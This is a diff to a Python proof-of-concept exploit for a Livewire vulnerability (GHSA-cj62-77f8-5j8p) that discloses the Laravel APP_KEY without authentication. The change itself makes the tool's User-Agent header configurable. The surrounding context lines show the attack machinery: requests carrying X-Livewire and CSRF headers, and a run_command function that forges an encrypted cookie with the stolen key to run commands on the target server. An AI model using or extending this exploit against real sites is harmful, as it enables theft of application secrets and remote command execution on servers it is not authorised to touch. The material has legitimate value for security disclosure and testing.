@@ -27,6 +27,11 @@ import urllib.error
 import urllib.parse
 import urllib.request
 
+USER_AGENT = (
+    "Mozilla/5.0 AppleWebKit/537.36 "
+    "(GHSA-cj62-77f8-5j8p; +https://github.com/joshuavanderpoll/GHSA-cj62-77f8-5j8p)"
+)
+
 
 def session(insecure):
     handlers = [urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar())]
@@ -38,7 +43,7 @@ def session(insecure):
 
 
 def fetch(opener, url, timeout):
-    request = urllib.request.Request(url, headers={"User-Agent": "poc-ghsa-cj62"})
+    request = urllib.request.Request(url, headers={"User-Agent": USER_AGENT})
     try:
         with opener.open(request, timeout=timeout) as answer:
             return answer.status, answer.read().decode("utf-8", "replace")
@@ -51,7 +56,7 @@ def send(opener, url, body, content_type, token, referer, timeout):
     request.add_header("Content-Type", content_type)
     request.add_header("X-Livewire", "true")
     request.add_header("Accept", "application/json")
-    request.add_header("User-Agent", "poc-ghsa-cj62")
+    request.add_header("User-Agent", USER_AGENT)
     if token:
         request.add_header("X-CSRF-TOKEN", token)
     if referer:
@@ -376,7 +381,7 @@ def run_command(base, app_key, command, cookie_name, timeout, insecure):
         laravel_encrypt(key, (cookie_value_prefix(sid, key) + data).encode()),
     )
     request = urllib.request.Request(
-        base + "/", headers={"Cookie": cookie, "User-Agent": "poc-ghsa-cj62"}
+        base + "/", headers={"Cookie": cookie, "User-Agent": USER_AGENT}
     )
     try:
         opener.open(request, timeout=timeout).read()
@@ -448,6 +453,7 @@ def make_report(color):
 
 
 def main():
+    global USER_AGENT
     parser = argparse.ArgumentParser(
         description="GHSA-cj62-77f8-5j8p: unauthenticated APP_KEY disclosure in Livewire 4.3.2-4.4.13."
     )
@@ -474,15 +480,24 @@ def main():
     parser.add_argument("--json", action="store_true", help="print the result as JSON")
     parser.add_argument(
         "--timeout",
+        "-timeout",
         type=float,
         default=10.0,
         metavar="S",
         help="seconds to wait for a reply (10)",
     )
     parser.add_argument(
+        "--user-agent",
+        "-useragent",
+        default=USER_AGENT,
+        metavar="UA",
+        help="User-Agent header to send",
+    )
+    parser.add_argument(
         "--insecure", action="store_true", help="accept any TLS certificate"
     )
     args = parser.parse_args()
+    USER_AGENT = args.user_agent
 
     color = paint()
     if not args.json:
